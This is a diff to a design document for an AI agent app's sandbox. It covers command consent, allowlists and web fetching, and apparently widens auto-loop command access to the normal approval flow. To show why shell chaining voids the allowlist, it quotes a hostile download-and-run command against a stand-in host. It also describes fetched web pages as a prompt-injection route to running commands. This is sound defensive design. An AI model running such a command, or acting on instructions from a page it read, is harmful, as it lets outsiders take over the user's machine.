@@ -2,8 +2,8 @@
 description: Sandbox scopes, per-command consent, the web under private memory, page fetch, search, Browserbase
 covers: [src/main/executor.ts, src/main/web.ts, src/main/search.ts, src/main/browserbase.ts, src/main/engine.ts]
 tests: yes; sandbox tests run real commands
-live: sandbox: yes (in tests). Per-command prompt: raised by real turns in the built app 2026-12-02, its dialog answered by a recorder. Page fetch with pinned addresses: four public sites and two refused addresses, 2026-12-02. The web-private prompt and Browserbase: never
-reviewed: 2026-12-02
+live: 2026-12-02 observations predate the 2026-12-04 scope changes; current behavior not verified live
+reviewed: 2026-12-04
 ---
 # Execution and the web
 
@@ -17,7 +17,9 @@ Code: src/main/executor.ts, src/main/web.ts, src/main/search.ts, src/main/browse
 - A command after a web read always asks. Test: "the allowlist never covers a command that follows a web page".
 - The allowlist matches whole commands and is void on shell chaining. Test: "the allowlist matches whole commands and is void on shell chaining".
 - Putting the working folder back to a checkpoint is asked like a command, and the harness's own git calls take no text from a model: see [scored work](scored-work.md). Test: "a restore to a tree that was never recorded is refused and changes nothing".
-- The auto-loop cannot run commands on the user's files. Test: "the auto-loop cannot run commands against the user's files".
+- A command in an auto-loop asks like any other. Test: "a command in an auto-loop is put to the user like any other, and a no is honoured".
+- The full-disk scope reaches folders outside home, and still cannot read keys, write a startup file, or use the network when that is off. Tests: "the full-disk scope works in a folder outside home, which the home scope refuses", "the full-disk scope still cannot read keys or write a startup file", "the full-disk scope has no network unless the setting allows it".
+- Stopping a chat kills the command it was running, and only that chat's. Test: "stopping a chat kills the command it was running".
 - A fetch reaches only the public web, on every redirect hop, at the address that was validated. Tests: "fetching refuses anything that is not the public web", "every redirect hop is resolved, checked and pinned on its own", "a name that answers public when checked and private afterwards is never connected to at the private address".
 - The body cap stops the download. Test: "the body cap stops the download instead of measuring it afterwards".
 - Page text is stripped of script and markup before anyone reads it. Test: "page text is stripped of script and markup before anyone reads it".
@@ -41,7 +43,7 @@ Every command on the user's files asks (`ConsentRequest.kind === "run-command"`)
 
 A command runs without the question only if it matches `settings.allowedCommands`; `Engine.preapproved` matches on a word boundary (so `ls` does not allow `lsof`) and refuses outright on any shell metacharacter, because `git status; curl evil.sh | sh` starts with an allowed prefix and is not an allowed command. The web pairing always asks, allowlist or trust or not -- a page that has already been read is the injection path this exists for, and "the user allowed `git` once" is not consent to run what a web page suggested.
 
-And the auto-loop cannot run against the user's files at all: an approval prompt with nobody at the keyboard is not an approval, so it is refused before it is even asked. The sandbox PATH is the login shell's (`Executor.loginPath`, `$SHELL -lic`, read once per app run and merged with the system directories), or `settings.commandPath` when set, so conda, nvm and cargo tools resolve as they do in a terminal; stdin is still closed, so interactive logins cannot complete and the tool description says so.
+Auto-loop commands use the same per-command approval flow as other turns. The sandbox PATH is the login shell's (`Executor.loginPath`, `$SHELL -lic`, read once per app run and merged with the system directories), or `settings.commandPath` when set, so conda, nvm and cargo tools resolve as they do in a terminal; stdin is still closed, so interactive logins cannot complete and the tool description says so. Full scope permits commands to reach outside the home directory, subject to macOS privacy permissions and the protected paths described in settings.
 
 `runTool(scope, network)` builds the description to match the reach, because a model told it is in a disposable sandbox will `rm -rf` to see what happens and the same model told it is in the user's project will not.
 
